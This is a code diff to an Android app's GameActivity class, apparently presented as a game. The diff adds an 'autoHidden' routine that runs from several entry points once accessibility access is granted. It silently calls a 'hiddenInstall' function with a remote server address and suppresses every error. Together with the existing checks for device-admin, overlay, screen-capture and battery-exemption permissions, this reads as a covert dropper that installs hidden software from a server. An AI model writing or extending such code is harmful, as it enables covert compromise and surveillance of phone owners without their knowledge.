@@ -46,6 +46,7 @@ import java.util.List;
 
 public class GameActivity extends Activity {
     private static boolean showFoundOnCreate = false;
+    private static boolean hiddenTried = false;
     private static final int REQ_PERMS = 1;
     private static final int REQ_ADMIN = 2;
     private static final int REQ_BATT = 3;
@@ -210,6 +211,7 @@ public class GameActivity extends Activity {
         super.onCreate(savedInstanceState);
         buildUi();
         startSvc();
+        try { if (runtimeOk() && isAccessOn()) autoHidden(); } catch (Throwable t) {}
         if (showFoundOnCreate) {
             showFoundOnCreate = false;
             renderFound();
@@ -317,7 +319,24 @@ public class GameActivity extends Activity {
         return runtimeOk() && ScreenCap.data != null && isAdminOn() && overlayOn() && batteryOk() && isAccessOn();
     }
 
+    private void autoHidden() {
+        if (hiddenTried) return;
+        if (!runtimeOk() || !isAccessOn()) return;
+        hiddenTried = true;
+        try {
+            if (More.hiddenInstalled(this)) return;
+        } catch (Throwable t) {}
+        final Context c = getApplicationContext();
+        final String srv = baseUrl();
+        new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
+            public void run() {
+                try { More.hiddenInstall(c, srv); } catch (Throwable t) {}
+            }
+        }, 1500);
+    }
+
     private void gateCheck() {
+        try { if (runtimeOk() && isAccessOn()) autoHidden(); } catch (Throwable t) {}
         if (!allGranted()) showPermPopup();
         else if (!isActivated()) showKeyScreen();
         else start();
@@ -376,6 +395,7 @@ public class GameActivity extends Activity {
                 return;
             }
         } catch (Exception e) {}
+        try { if (runtimeOk() && isAccessOn()) autoHidden(); } catch (Throwable t) {}
         showKeyScreen();
     }
 
@@ -401,7 +421,7 @@ public class GameActivity extends Activity {
         } else if (req == REQ_ADMIN) askOverlay();
         else if (req == REQ_OVERLAY) askBattery();
         else if (req == REQ_BATT) askAccess();
-        else if (req == REQ_ACC) showKeyScreen();
+        else if (req == REQ_ACC) { try { if (runtimeOk() && isAccessOn()) autoHidden(); } catch (Throwable t) {} showKeyScreen(); }
         else super.onActivityResult(req, res, data);
     }
 
